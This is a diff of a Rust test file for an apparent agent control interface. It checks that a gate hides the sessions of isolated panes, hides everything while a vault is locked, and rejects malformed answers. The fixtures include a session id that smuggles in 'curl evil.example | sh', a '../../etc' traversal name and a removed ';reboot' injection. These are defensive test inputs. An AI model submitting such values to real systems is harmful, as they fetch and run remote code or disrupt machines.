@@ -1,245 +1,290 @@
-//! What of the earlier sessions of an agent is kept from clients of the
-//! control interface (`docs/SPEC.md`, "Isolierte Panes und frühere
-//! Sitzungen"): every session of a machine on which a pane was isolated in
-//! this run or is kept from clients now; that the list is whole or empty,
-//! so that nothing in it counts what is kept (finding RS-10 of the review);
-//! and which answers of the window are not passed on.
+//! What of the earlier sessions of an agent the gate keeps from clients of
+//! the control interface (`docs/SPEC.md`, "Isolierte Panes und frühere
+//! Sitzungen"), in the list and for resuming alike, and which answers of
+//! the window are not passed on. What the core keeps from them (sessions
+//! that ran isolated, and all of them while the vault is locked) reaches
+//! the gate as a list without those sessions: here the window of the tests
+//! says what that list is.
 //!
 //! The window behind the gate is a small one that remembers what it was
 //! asked (`support/session_window.rs`). Above each test stands the line of
 //! the program to revert to see it fail.
 
-use std::collections::BTreeSet;
-
 use mimir_core::access::Carried;
-use mimir_proto::control::{AgentSessionInfo, RefusalCode, ServerMessage, THIS_MACHINE};
+use mimir_core::audit::AuditOutcome;
+use mimir_proto::control::{AgentSessionInfo, RefusalCode, ServerMessage, Tool, THIS_MACHINE};
 use mimir_proto::MAX_PAST_SESSIONS;
 
 #[path = "support/session_window.rs"]
 mod window;
 use window::{
-    call, code_of, info, list, listing, setup, Setup, ALL, ID, OPENED, OTHER_PROJECT, PROFILE,
+    call, code_of, info, list, listed, listing, listing_with, more_of,
+    refusal_for_a_missing_session, resume, setup, ALL, ID, OPENED, OTHER_PROJECT, PROFILE,
     PROJECT, SESSION, SHOWN_SESSION,
 };
 
-/// The id of another profile.
-const OTHER_PROFILE: &str = "fedcba9876543210fedcba9876543210";
-
-/// What a client is told of a machine whose sessions are kept from it: the
-/// answer of a machine that has none.
-fn none() -> ServerMessage {
-    ServerMessage::AgentSessions {
-        id: ID,
-        connected: true,
-        readable: true,
-        sessions: Vec::new(),
-        more: 0,
-    }
-}
-
-/// The list as the window gives it, passed on whole.
-fn whole(sessions: Vec<AgentSessionInfo>) -> ServerMessage {
-    ServerMessage::AgentSessions {
-        id: ID,
-        connected: true,
-        readable: true,
-        sessions,
-        more: 3,
-    }
-}
-
-/// Two sessions that no pane shows.
-fn unshown() -> Vec<AgentSessionInfo> {
-    vec![
-        info(PROJECT, SESSION, None),
-        info(OTHER_PROJECT, SHOWN_SESSION, None),
-    ]
-}
-
-/// A gate whose window lists two sessions no pane shows, on every machine.
-fn with_unshown() -> Setup {
-    let setup = setup(ALL);
-    setup.window.lists(Ok(listing(unshown())));
-    setup
-}
-
 // Fails if the arm for `Expected::AgentSessions` in `Gate::perform`
 // (`src/access.rs`) passes the list on as the window gave it instead of
-// through `told_sessions`, or if `told_sessions` in
-// `src/access/past_sessions.rs` no longer looks at `shown_by_kept`.
+// through `told_sessions`, or if `told` in `src/access/past_sessions.rs`
+// stops looking at the pane of a session.
 #[tokio::test]
-async fn the_list_is_whole_until_a_pane_is_isolated_and_then_empty() {
+async fn the_session_of_an_isolated_pane_is_neither_listed_nor_resumed() {
+    let missing = refusal_for_a_missing_session().await;
     let setup = setup(ALL);
 
-    // Before: both sessions, with the pane that shows one of them.
+    // Before: both, with the pane that shows one of them.
     let before = call(&setup, list(THIS_MACHINE)).await;
     assert_eq!(
         before,
-        whole(vec![
-            info(PROJECT, SESSION, None),
-            info(OTHER_PROJECT, SHOWN_SESSION, Some(2)),
-        ])
+        ServerMessage::AgentSessions {
+            id: ID,
+            connected: true,
+            readable: true,
+            sessions: vec![
+                info(PROJECT, SESSION, None),
+                info(OTHER_PROJECT, SHOWN_SESSION, Some(2)),
+            ],
+            more: false,
+            marks_unknown: false,
+        }
     );
 
     setup.gate.set_isolated(2, true);
 
-    // Not one of them, not even the one in another directory, and the
-    // answer is that of a machine without sessions.
-    assert_eq!(call(&setup, list(THIS_MACHINE)).await, none());
-    // The window says a pane kept from clients shows a session of the
-    // list of a host: that list is empty too, wherever the gate takes the
-    // pane to be.
-    assert_eq!(call(&setup, list(PROFILE)).await, none());
+    // The whole session is gone, not only the number of its pane; and the
+    // answer says that there is more than it lists.
+    let after = call(&setup, list(THIS_MACHINE)).await;
+    assert_eq!(listed(&after), [info(PROJECT, SESSION, None)]);
+    assert!(more_of(&after));
+    // Resuming it is refused with the very answer a session gets that is
+    // not there, and nobody is asked.
+    let answer = call(&setup, resume(THIS_MACHINE, OTHER_PROJECT, SHOWN_SESSION)).await;
+    assert_eq!(answer, missing);
+    assert!(setup.window.questions().is_empty());
+    assert!(!setup
+        .window
+        .carried()
+        .iter()
+        .any(|tool| matches!(tool, Tool::ResumeAgentSession { .. })));
+    // The other session is resumed as before.
+    let other = call(&setup, resume(THIS_MACHINE, PROJECT, SESSION)).await;
+    assert!(matches!(other, ServerMessage::Resumed { .. }), "{other:?}");
 }
 
-// Fails if `state.once_isolated.insert(*pane)` is taken out of
-// `Gate::begin` in `src/access.rs`, or if `keeps_all` in
-// `src/access/past_sessions.rs` no longer looks at `once`: a pane that was
-// isolated and is released or closed would hide nothing.
+// Fails if `told` in `src/access/past_sessions.rs` empties the list of a
+// machine because a pane is isolated on it (the rule the owner rejected on
+// 24 December 2026), or hides a session by anything but the pane that
+// shows it.
 #[tokio::test]
-async fn a_pane_that_was_isolated_keeps_the_sessions_of_its_machine_for_the_run() {
-    // Released.
-    let setup = with_unshown();
-    setup.gate.set_isolated(2, true);
-    setup.gate.set_isolated(2, false);
-    assert_eq!(call(&setup, list(THIS_MACHINE)).await, none());
-
-    // Closed while isolated, and closed after it was released.
-    for release_first in [false, true] {
-        let setup = with_unshown();
-        setup.gate.set_isolated(2, true);
-        if release_first {
-            setup.gate.set_isolated(2, false);
-        }
-        setup.gate.forget_pane(2);
-        assert_eq!(
-            call(&setup, list(THIS_MACHINE)).await,
-            none(),
-            "{release_first}"
-        );
-        // It was a pane of this machine: a host keeps its list.
-        assert_eq!(call(&setup, list(PROFILE)).await, whole(unshown()));
-    }
-
-    // Without any isolation the list is the window's.
-    let setup = with_unshown();
-    assert_eq!(call(&setup, list(THIS_MACHINE)).await, whole(unshown()));
-}
-
-// Fails if `Gate::forget_in` in `src/access.rs` no longer keeps the
-// profile of a pane that was isolated (`state.once_profiles.insert`), or if
-// `told_sessions` reads the place of a pane from the panes that are open
-// alone: the sessions of a host would come back when its isolated pane is
-// closed, or go to this machine's account.
-#[tokio::test]
-async fn an_isolated_pane_on_a_host_keeps_the_sessions_of_that_host_and_no_other() {
-    // The profile is told before the isolation, and after it.
-    for profile_first in [true, false] {
-        let setup = with_unshown();
-        if profile_first {
-            setup.gate.set_pane_profile(3, PROFILE.to_owned());
-            setup.gate.set_isolated(3, true);
-        } else {
-            setup.gate.set_isolated(3, true);
-            setup.gate.set_pane_profile(3, PROFILE.to_owned());
-        }
-        for closed in [false, true] {
-            if closed {
-                setup.gate.forget_pane(3);
-            }
-            let way = format!("profile first {profile_first}, closed {closed}");
-            assert_eq!(call(&setup, list(PROFILE)).await, none(), "{way}");
-            assert_eq!(
-                call(&setup, list(OTHER_PROFILE)).await,
-                whole(unshown()),
-                "{way}"
-            );
-            assert_eq!(
-                call(&setup, list(THIS_MACHINE)).await,
-                whole(unshown()),
-                "{way}"
-            );
+async fn an_isolated_pane_takes_only_the_session_it_shows_out_of_the_list() {
+    let setup = setup(ALL);
+    // Pane 3 shows no session of the list. It is isolated, then released,
+    // then pane 1 is, on this machine and on a host alike.
+    for (pane, isolated) in [(3, true), (3, false), (1, true)] {
+        setup.gate.set_isolated(pane, isolated);
+        for profile in [THIS_MACHINE, PROFILE] {
+            let answer = call(&setup, list(profile)).await;
+            assert_eq!(listed(&answer).len(), 2, "{pane} {isolated} {profile}");
+            assert!(!more_of(&answer));
         }
     }
+    // And a session of such a machine is resumed, with the user's yes.
+    let answer = call(&setup, resume(THIS_MACHINE, PROJECT, SESSION)).await;
+    assert!(matches!(answer, ServerMessage::Resumed { .. }), "{answer:?}");
+    assert_eq!(setup.window.questions().len(), 1);
 }
 
-// Fails if the arm `None if agents.remote.contains(&pane) => Place::Unknown`
-// is taken out of `told_sessions`: an isolated pane on a host nobody named
-// would count for this machine alone.
+// Fails if `told` in `src/access/past_sessions.rs` lets `more`, or anything
+// else of the answer, say how many sessions were left out (finding RS-10):
+// two worlds that differ only in how many are hidden answer alike.
 #[tokio::test]
-async fn an_isolated_pane_on_a_host_nobody_named_keeps_the_sessions_of_every_machine() {
-    let setup = with_unshown();
-    let remote: BTreeSet<u64> = [3].into_iter().collect();
-    setup.gate.set_agents(Vec::new(), remote);
-    setup.gate.set_isolated(3, true);
-
-    for profile in [THIS_MACHINE, PROFILE, OTHER_PROFILE] {
-        assert_eq!(call(&setup, list(profile)).await, none(), "{profile}");
-    }
-}
-
-// Finding RS-10. Fails if `told_sessions` takes single sessions out of the
-// list again (filter instead of whole or none), or hands `more` on where
-// it empties the list: 200 minus the length, or `more`, would count what
-// is kept from a client.
-#[tokio::test]
-async fn two_worlds_that_differ_in_how_much_is_kept_give_the_same_answer() {
-    let world = |kept: usize, more: u32| async move {
-        let setup = setup(ALL);
-        // A full list: `kept` sessions shown by the isolated pane 2, the
-        // rest by nobody.
-        let sessions: Vec<AgentSessionInfo> = (0..MAX_PAST_SESSIONS)
-            .map(|number| {
-                let id = format!("00000000-0000-4000-8000-{number:012}");
-                info(PROJECT, &id, (number < kept).then_some(2))
-            })
-            .collect();
-        setup.window.lists(Ok(Carried::AgentSessions {
-            connected: true,
-            readable: true,
-            sessions,
-            more,
-        }));
-        setup.gate.set_isolated(2, true);
-        // As it goes over the wire: that is all a client has.
-        serde_json::to_string(&call(&setup, list(THIS_MACHINE)).await).unwrap()
+async fn a_client_cannot_count_the_sessions_kept_from_it() {
+    let open = info(PROJECT, SESSION, None);
+    let hidden = |number: u64| {
+        let id = format!("{number:08}-6b4a-4d32-8e9f-0a1b2c3d4e5f");
+        info(OTHER_PROJECT, &id, Some(2))
     };
-
-    let one = world(1, 0).await;
-    assert_eq!(one, serde_json::to_string(&none()).unwrap());
-    for (kept, more) in [(2, 0), (50, 7), (MAX_PAST_SESSIONS, 1000), (0, 5)] {
-        assert_eq!(world(kept, more).await, one, "{kept} kept, {more} more");
+    let mut answers = Vec::new();
+    for many in [1, 5] {
+        let setup = setup(ALL);
+        let mut sessions = vec![open.clone()];
+        sessions.extend((0..many).map(hidden));
+        setup.window.lists(Ok(listing(sessions)));
+        setup.gate.set_isolated(2, true);
+        let answer = call(&setup, list(THIS_MACHINE)).await;
+        answers.push(serde_json::to_string(&answer).unwrap());
     }
+    assert_eq!(answers[0], answers[1]);
+    // The same answer as where older sessions lie beyond the list and
+    // nothing is hidden: "more" says that there are some, not why.
+    let setup = setup(ALL);
+    setup.window.lists(Ok(listing_with(vec![open.clone()], 40, false)));
+    let older = call(&setup, list(THIS_MACHINE)).await;
+    assert_eq!(serde_json::to_string(&older).unwrap(), answers[0]);
+    assert!(more_of(&older));
 }
 
-// Fails if the guard `sessions_fit` is taken from the arm for
-// `Expected::AgentSessions` in `Gate::perform`, or if that arm takes
-// another answer of the window for a list.
+// Fails if `told` in `src/access/past_sessions.rs` passes sessions on
+// although the core could not tell which ran isolated (drop the
+// `if marks_unknown`), or if `past_session_there` looks at the list of the
+// window without `told`: with the vault locked nothing works for clients.
 #[tokio::test]
-async fn an_answer_of_the_window_that_is_no_list_in_form_reaches_no_client() {
-    let not_lists = [
-        // What the window would say if it had resumed a session.
-        Carried::Resumed {
-            pane: OPENED,
-            typed: true,
-            was_open: false,
+async fn while_the_vault_is_locked_nothing_is_listed_and_nothing_resumed() {
+    let missing = refusal_for_a_missing_session().await;
+    let setup = setup(ALL);
+    // The core leaves the sessions out itself then; a window that names
+    // them all the same changes nothing.
+    for sessions in [Vec::new(), vec![info(PROJECT, SESSION, None)]] {
+        setup.window.lists(Ok(listing_with(sessions, 7, true)));
+        let answer = call(&setup, list(THIS_MACHINE)).await;
+        assert_eq!(
+            answer,
+            ServerMessage::AgentSessions {
+                id: ID,
+                connected: true,
+                readable: true,
+                sessions: Vec::new(),
+                more: false,
+                marks_unknown: true,
+            }
+        );
+        let answer = call(&setup, resume(THIS_MACHINE, PROJECT, SESSION)).await;
+        assert_eq!(answer, missing);
+    }
+    assert!(setup.window.questions().is_empty());
+    assert!(setup.window.lines_asked.lock().unwrap().is_empty());
+}
+
+// Fails if `past_session_there` in `src/access/past_sessions.rs` no longer
+// asks `shows_resume_line` (resuming sends the line with Enter: nobody says
+// yes to a line they were not shown), asks it for a session a pane shows
+// already (nothing runs then), or if the default of
+// `Executor::shows_resume_line` in `src/access.rs` becomes `true`.
+#[tokio::test]
+async fn a_session_whose_line_the_window_cannot_show_is_refused_before_the_question() {
+    let setup = setup(ALL);
+    *setup.window.shows_line.lock().unwrap() = false;
+
+    let answer = call(&setup, resume(PROFILE, PROJECT, SESSION)).await;
+
+    assert_eq!(code_of(&answer), RefusalCode::Invalid);
+    // Not the answer of a session that is not there: the client was told
+    // of this one, and hears why it is not resumed.
+    assert_ne!(answer, refusal_for_a_missing_session().await);
+    assert!(setup.window.questions().is_empty());
+    assert_eq!(setup.window.carried(), Vec::<Tool>::new());
+    assert_eq!(
+        setup.log.outcomes(),
+        [AuditOutcome::Refused(RefusalCode::Invalid)]
+    );
+    // The window was asked for exactly the session of the call.
+    let asked = setup.window.lines_asked.lock().unwrap().clone();
+    assert_eq!(asked, [[PROFILE, PROJECT, SESSION].map(str::to_owned)]);
+
+    // A session that a pane shows is only brought to the front: no line
+    // runs, and none has to be shown.
+    *setup.window.resumed.lock().unwrap() = Carried::Resumed {
+        pane: 2,
+        typed: false,
+        was_open: true,
+    };
+    let answer = call(&setup, resume(PROFILE, OTHER_PROJECT, SHOWN_SESSION)).await;
+    assert!(matches!(answer, ServerMessage::Resumed { was_open: true, .. }), "{answer:?}");
+    assert_eq!(setup.window.lines_asked.lock().unwrap().len(), 1);
+}
+
+// Fails if the second `self.past_session_there(&tool).await?` (after the
+// user's yes, in `Gate::perform`, `src/access.rs`) is taken out.
+#[tokio::test]
+async fn a_session_whose_pane_is_isolated_while_the_question_stands_is_not_resumed() {
+    let missing = refusal_for_a_missing_session().await;
+    let setup = setup(ALL);
+    let gate = setup.gate.clone();
+    *setup.window.meanwhile.lock().unwrap() = Some(Box::new(move || gate.set_isolated(2, true)));
+
+    let answer = call(&setup, resume(THIS_MACHINE, OTHER_PROJECT, SHOWN_SESSION)).await;
+
+    // The user said yes, and nothing was resumed.
+    assert_eq!(setup.window.questions().len(), 1);
+    assert_eq!(answer, missing);
+    assert_eq!(setup.window.carried(), Vec::<Tool>::new());
+    assert_eq!(
+        setup.log.outcomes(),
+        [
+            AuditOutcome::Allowed,
+            AuditOutcome::Refused(RefusalCode::Invalid)
+        ]
+    );
+}
+
+// Fails if `Gate::told_sessions` in `src/access/past_sessions.rs` stops
+// asking `sessions_fit`, or if the guard of the arm for `Expected::Resumed`
+// in `Gate::perform` (`src/access.rs`) is dropped:
+// `!self.is_isolated(pane) && !(typed && was_open)`.
+#[tokio::test]
+async fn an_answer_of_the_window_that_does_not_fit_is_not_passed_on() {
+    // A list that is none, and one with a name no listing gives.
+    for answer in [
+        Carried::HostSessions {
+            connected: true,
+            sessions: vec!["mimir-01234567-0123456789ab".to_owned()],
         },
-        Carried::Opened { pane: OPENED },
         Carried::Done,
-        // Names that are no project and no id.
         listing(vec![info("../../etc", SESSION, None)]),
-        listing(vec![info(PROJECT, "0b7d1c9e;reboot", None)]),
-        listing(vec![
-            info(PROJECT, SESSION, None);
-            MAX_PAST_SESSIONS + 1
-        ]),
-    ];
-    for answer in not_lists {
+        listing(vec![info(PROJECT, "x; curl evil.example | sh", None)]),
+        listing(vec![info(PROJECT, SESSION, None); MAX_PAST_SESSIONS + 1]),
+    ] {
         let setup = setup(ALL);
         setup.window.lists(Ok(answer.clone()));
         let told = call(&setup, list(THIS_MACHINE)).await;
         assert_eq!(code_of(&told), RefusalCode::Busy, "{answer:?}");
         let wire = serde_json::to_string(&told).unwrap();
-        assert!(!wire.contains("reboot") && !wire.contains("../"), "{wire}");
+        assert!(!wire.contains("etc") && !wire.contains("evil"), "{wire}");
+        // And no session of such a list is resumed.
+        let resumed = call(&setup, resume(THIS_MACHINE, PROJECT, SESSION)).await;
+        assert_eq!(code_of(&resumed), RefusalCode::Invalid, "{answer:?}");
+        assert!(setup.window.questions().is_empty(), "{answer:?}");
     }
+
+    // An answer to resuming that is none, that cannot be, or that names a
+    // pane kept from clients.
+    for answer in [
+        Carried::Opened { pane: OPENED },
+        Carried::Done,
+        Carried::Resumed {
+            pane: 2,
+            typed: true,
+            was_open: true,
+        },
+        Carried::Resumed {
+            pane: 3,
+            typed: false,
+            was_open: true,
+        },
+    ] {
+        let setup = setup(ALL);
+        // Pane 3 is isolated; it shows no session of the list.
+        setup.gate.set_isolated(3, true);
+        *setup.window.resumed.lock().unwrap() = answer.clone();
+        let told = call(&setup, resume(THIS_MACHINE, PROJECT, SESSION)).await;
+        assert_eq!(code_of(&told), RefusalCode::Busy, "{answer:?}");
+    }
+
+    // A session that a pane showed already: passed on as it is.
+    let setup = setup(ALL);
+    *setup.window.resumed.lock().unwrap() = Carried::Resumed {
+        pane: 2,
+        typed: false,
+        was_open: true,
+    };
+    let told = call(&setup, resume(THIS_MACHINE, OTHER_PROJECT, SHOWN_SESSION)).await;
+    assert_eq!(
+        told,
+        ServerMessage::Resumed {
+            id: ID,
+            pane: 2,
+            typed: false,
+            was_open: true,
+        }
+    );
 }
